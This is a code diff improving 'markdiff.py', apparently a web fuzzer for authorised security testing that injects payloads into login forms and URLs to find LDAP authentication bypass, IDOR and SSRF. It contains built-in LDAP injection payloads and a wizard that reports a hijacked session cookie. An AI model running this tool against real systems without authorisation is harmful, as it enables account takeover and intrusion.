@@ -23,7 +23,7 @@ Put the marker  FUZZ  where the payload goes (in --data for POST, or in -u/URL).
 Examples:
   # auth-bypass hunt on an LDAP login (built-in trust payloads incl. empty pass)
   markdiff.py -u http://T/login -X POST \
-      --data 'username=calde_ldap&password=FUZZ&ldapuri=ldap://172.16.0.2:389'
+      --data 'username=VALID_USER&password=FUZZ&ldapuri=ldap://INTERNAL_IP:389'
 
   # tamper a numeric id for IDOR, wordlist of ids
   markdiff.py -u 'http://T/blog/FUZZ' -X GET -w ids.txt
@@ -32,7 +32,7 @@ Examples:
   markdiff.py -u http://T/login -X POST --ssrf \
       --data 'username=a&password=b&ldapuri=ldap://FUZZ:389' -w hosts.txt
 """
-import argparse, concurrent.futures as cf, re, statistics, sys, time
+import argparse, concurrent.futures as cf, re, statistics, sys, threading, time
 from urllib.parse import quote, urljoin, urlparse
 
 try:
@@ -63,75 +63,139 @@ BUILTIN = [
     "'", '"', "*)(uid=*))(|(uid=*", "admin)(&)",   # basic injection probes
 ]
 
-def send(sess, args, payload):
-    """Fire one request with payload substituted at the FUZZ marker."""
-    val = quote(payload, safe="") if args.urlencode else payload
-    url = args.url.replace(FUZZ, val)
-    data = args.data.replace(FUZZ, val) if args.data else None
-    headers = dict(h.split(":", 1) for h in args.header) if args.header else {}
-    headers = {k.strip(): v.strip() for k, v in headers.items()}
+def _parse_headers(args):
+    headers = {}
+    for h in (args.header or []):
+        if ":" not in h:
+            raise SystemExit(f"[!] -H expects 'Name: value', got {h!r}")
+        k, v = h.split(":", 1)
+        headers[k.strip()] = v.strip()
+    return headers
+
+
+def _parse_cookies(args):
     cookies = {}
     if args.cookie:
         for kv in args.cookie.split(";"):
             if "=" in kv:
-                k, v = kv.split("=", 1); cookies[k.strip()] = v.strip()
+                k, v = kv.split("=", 1)
+                cookies[k.strip()] = v.strip()
+    return cookies
+
+
+def _body_dict(template, payload):
+    """Build the form body as a dict, substituting the payload into VALUES only.
+
+    Substituting into the raw body string before splitting on '&'/'=' meant a
+    payload containing those characters silently restructured the request into
+    extra fields instead of tampering with one field -- so 'a&admin=1' tested
+    something entirely different from what it looked like.
+    """
+    if not template:
+        return None
+    out = {}
+    for pair in template.split("&"):
+        if "=" in pair:
+            k, v = pair.split("=", 1)
+        else:
+            k, v = pair, ""
+        out[k.replace(FUZZ, payload)] = v.replace(FUZZ, payload)
+    return out
+
+
+_thread_local = threading.local()
+
+def _session():
+    """One Session per thread.
+
+    requests.Session is not thread-safe, and its cookie jar is shared mutable
+    state: with allow_redirects=False the baseline (or the first payload that
+    authenticates) planted a Set-Cookie that was then replayed on every later
+    request, poisoning the diff and making NEW-COOKIE -- the tool's headline
+    signal -- order-dependent and unreproducible.
+    """
+    s = getattr(_thread_local, "sess", None)
+    if s is None:
+        s = requests.Session()
+        _thread_local.sess = s
+    s.cookies.clear()
+    return s
+
+
+def send(args, payload, baseline_body=None):
+    """Fire one request with payload substituted at the FUZZ marker."""
+    val = quote(payload, safe="") if args.urlencode else payload
+    url = args.url.replace(FUZZ, val)
+    data = _body_dict(args.data, val) if args.data else None
+    try:
+        headers = _parse_headers(args)
+    except SystemExit:
+        raise
+    cookies = _parse_cookies(args)
+    sess = _session()
     t0 = time.time()
     try:
-        r = sess.request(args.method, url, data=_kv(data), headers=headers,
+        r = sess.request(args.method, url, data=data, headers=headers,
                          cookies=cookies, timeout=args.timeout,
-                         allow_redirects=False, verify=False,
+                         allow_redirects=False, verify=getattr(args, "verify_tls", False),
                          proxies={"http": args.proxy, "https": args.proxy} if args.proxy else None)
         dt = time.time() - t0
         setc = "; ".join(sorted(r.cookies.keys()))
         loc = r.headers.get("Location", "")
-        reflected = payload != "" and len(payload) > 2 and payload in r.text
+        body = r.text
+        # Only count reflection if the payload is NOT already in the baseline --
+        # payloads like 'admin', 'true' and 'null' occur naturally in most pages.
+        reflected = (payload != "" and len(payload) > 2 and payload in body
+                     and not (baseline_body and payload in baseline_body))
         return dict(payload=payload, code=r.status_code, size=len(r.content),
                     cookie=setc, cookies_full=dict(r.cookies), loc=loc,
-                    refl=reflected, t=dt, err="")
+                    refl=reflected, t=dt, err="", body=body)
     except requests.exceptions.Timeout:
         return dict(payload=payload, code=0, size=0, cookie="", cookies_full={},
-                    loc="", refl=False, t=args.timeout, err="timeout")
+                    loc="", refl=False, t=args.timeout, err="timeout", body="")
     except Exception as e:
         return dict(payload=payload, code=0, size=0, cookie="", cookies_full={},
-                    loc="", refl=False, t=time.time() - t0, err=type(e).__name__)
-
-def _kv(data):
-    """Turn 'a=b&c=d' body string into a dict for form-encoding (keeps &-safe)."""
-    if not data:
-        return None
-    out = {}
-    for pair in data.split("&"):
-        if "=" in pair:
-            k, v = pair.split("=", 1); out[k] = v
-        else:
-            out[pair] = ""
-    return out
+                    loc="", refl=False, t=time.time() - t0, err=type(e).__name__, body="")
 
 # ---- diff mode --------------------------------------------------------------
 def run_diff(args, payloads):
-    sess = requests.Session()
     base_val = args.baseline if args.baseline is not None else "wr0ng_baseline_x9y7z"
-    base = send(sess, args, base_val)
+    base = send(args, base_val)
+    base_body = base.get("body", "")
+    base_cookie_names = set(base.get("cookies_full") or {})
     print(CYN(f"[*] baseline  val={base_val!r}  code={base['code']} size={base['size']} "
               f"cookie={base['cookie'] or '-'} loc={base['loc'] or '-'} t={base['t']:.2f}s"))
     print(DIM(f"[*] fuzzing {len(payloads)} payloads on the FUZZ marker "
               f"(len tolerance +/-{args.len_tol}b)\n"))
     hit_list = []
     with cf.ThreadPoolExecutor(max_workers=args.threads) as ex:
-        for r in ex.map(lambda p: send(sess, args, p), payloads):
-            reasons = []
+        for r in ex.map(lambda p: send(args, p, base_body), payloads):
+            reasons, kinds = [], set()
             if r["err"]:
                 if args.show_all: print(DIM(f"    [err] {r['payload']!r} {r['err']}"))
                 continue
-            if r["code"] != base["code"]:                       reasons.append(f"code {base['code']}->{r['code']}")
-            if abs(r["size"] - base["size"]) > args.len_tol:    reasons.append(f"size {base['size']}->{r['size']}")
-            if r["cookie"] and r["cookie"] != base["cookie"]:   reasons.append(f"NEW-COOKIE[{r['cookie']}]")
-            if r["loc"] and r["loc"] != base["loc"]:            reasons.append(f"redirect[{r['loc']}]")
-            if r["refl"]:                                        reasons.append("REFLECTED")
+            if r["code"] != base["code"]:
+                reasons.append(f"code {base['code']}->{r['code']}"); kinds.add("code")
+            if abs(r["size"] - base["size"]) > args.len_tol:
+                reasons.append(f"size {base['size']}->{r['size']}"); kinds.add("size")
+            # Compare cookie NAMES against the baseline's, so a routine
+            # CSRF/PHPSESSID set on every response isn't reported as new.
+            new_cookies = set(r.get("cookies_full") or {}) - base_cookie_names
+            if new_cookies:
+                reasons.append(f"NEW-COOKIE[{'; '.join(sorted(new_cookies))}]")
+                kinds.add("cookie")
+                r["new_cookies"] = sorted(new_cookies)
+            if r["loc"] and r["loc"] != base["loc"]:
+                reasons.append(f"redirect[{r['loc']}]"); kinds.add("redirect")
+            if r["refl"]:
+                reasons.append("REFLECTED"); kinds.add("reflected")
             if reasons:
-                r["reasons"] = reasons
+                r["reasons"], r["kinds"] = reasons, kinds
                 hit_list.append(r)
-                tag = RED("[HIT]") if ("NEW-COOKIE" in " ".join(reasons) or "code" in " ".join(reasons)) else YEL("[dif]")
+                # Test the structured kinds, not a substring of the joined
+                # string -- "code" appears inside any redirect[...?code=...],
+                # which OAuth/SAML flows produce constantly.
+                tag = RED("[HIT]") if kinds & {"cookie", "code"} else YEL("[dif]")
                 shown = repr(r["payload"]) if r["payload"] != "" else "(empty value)"
                 print(f"  {tag} {GRN(shown)}  ->  {' | '.join(reasons)}")
             elif args.show_all:
@@ -143,10 +207,9 @@ def run_diff(args, payloads):
 
 # ---- ssrf timing mode -------------------------------------------------------
 def run_ssrf(args, payloads):
-    sess = requests.Session()
     rows = []
     with cf.ThreadPoolExecutor(max_workers=args.threads) as ex:
-        for r in ex.map(lambda p: send(sess, args, p), payloads):
+        for r in ex.map(lambda p: send(args, p), payloads):
             rows.append(r)
     times = [r["t"] for r in rows if r["err"] != "timeout"]
     fast = (statistics.median(times) if times else 0.1)
@@ -267,10 +330,16 @@ def wizard(args):
 
     base_root = "{0.scheme}://{0.netloc}".format(urlparse(form["action"]))
     print(CYN("\n  ========================= RESULT =========================\n"))
-    cookie_hit = next((h for h in hits if h.get("cookies_full")), None)
+    # Require an actual NEW-COOKIE finding, not merely any response that
+    # happened to carry a cookie. Apps set CSRF/PHPSESSID on every response, so
+    # keying off `cookies_full` alone declared "LOGGED YOU IN" whenever a
+    # payload differed by size -- a false positive on the tool's headline claim.
+    cookie_hit = next((h for h in hits if "cookie" in h.get("kinds", set())), None)
     if cookie_hit:
         pv = "an EMPTY value" if cookie_hit["payload"] == "" else f"'{cookie_hit['payload']}'"
-        cname, cval = next(iter(cookie_hit["cookies_full"].items()))
+        _new = cookie_hit.get("new_cookies") or sorted(cookie_hit["cookies_full"])
+        cname = _new[0]
+        cval = cookie_hit["cookies_full"][cname]
         print(GRN(f"  [WIN]  tampering '{tamper}' with {pv} LOGGED YOU IN."))
         print(      "         the server accepted it and handed back a session cookie:\n")
         print(RED(f"           {cname}={cval}\n"))
@@ -313,6 +382,8 @@ def main():
     p.add_argument("--baseline", help="explicit baseline value (default: a junk string)")
     p.add_argument("--len-tol", type=int, default=25, help="body-size diff tolerance in bytes (default 25)")
     p.add_argument("--urlencode", action="store_true", help="URL-encode each payload")
+    p.add_argument("--verify-tls", action="store_true",
+                   help="verify TLS certificates (off by default for lab targets)")
     p.add_argument("--ssrf", action="store_true", help="SSRF timing-oracle mode (classify by response time)")
     p.add_argument("-t", "--threads", type=int, default=10)
     p.add_argument("--timeout", type=float, default=10.0)
